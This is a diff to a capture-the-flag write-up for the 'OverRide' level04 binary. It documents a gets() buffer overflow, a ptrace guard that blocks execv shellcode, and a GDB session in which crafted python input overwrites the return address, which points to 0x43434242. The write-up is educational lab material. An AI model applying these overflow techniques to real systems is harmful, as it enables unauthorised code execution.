@@ -69,6 +69,8 @@ undefined4 main(void)
 
 In addition we see that the user input is not checked. The variable for it is called `local_a0` and stores up to 128 bytes, but the respective `gets()` call does not check if the user entered string exceeds the memory. There is also no further input sanitization, so this seems to be a good start for an exploit.
 
+But the decompiled code also reveals a security measure that was undertaken. It is not possible to use execv() here due to the use of `local_18 = ptrace(PTRACE_PEEKUSER,local_14,0x2c,0)` in the parent process. This makes the usual shellcode, that was injected in the previous levels, not usable.
+
 ## objdump
 
 ```bash
@@ -175,12 +177,38 @@ level04:     file format elf32-i386
  804882d:	90                   	nop
  804882e:	90                   	nop
  804882f:	90                   	nop
-
 ```
+
+# GDB
+
+Taking the ghidra code and the assembly code a good breaking point could be the return values to analyze the overflow of the variable the user input gets stored. During the child execution it is called after the getting the user input via gets(). The child process does not have any other purpose. The return value is calles at `0x0804881a`.
+
+```gdb
+level04@OverRide:~$ gdb -q level04 
+Reading symbols from /home/users/level04/level04...(no debugging symbols found)...done.
+(gdb) b *0x804881a
+Breakpoint 1 at 0x804881a
+(gdb) run <<< $(python -c 'print("0123456789" * 13)')
+(gdb) run <<< $(python -c 'print("0123456789" * 15 + "AAAABBBBCCCC")')
+Starting program: /home/users/level04/level04 <<< $(python -c 'print("0123456789" * 15 + "AAAABBBBCCCC")')
+[New process 1737]
+Give me some shellcode, k
+[Switching to process 1737]
+
+Breakpoint 1, 0x0804881a in main ()
+(gdb) c
+Continuing.
+
+Program received signal SIGSEGV, Segmentation fault.
+0x43434242 in ?? ()
+```
+
+The second return from the parent process is pointing to 0x43434242, what in our input string is "BBCC", just in little endian notation. So we can overwrite the return value to any other address. 
+
 
 # Vulnerability identification
 
-After decompiling the code with Ghidra and a first analysis we can see, that the first user input for the username is compared against the string 
+with the possibility to overflow the return value of the child to any other address, we have to find a way to get the passphrase without using execv(). One possibility could be to compile code that prints the passphrase directly.
 
 ```bash
 dat_wil
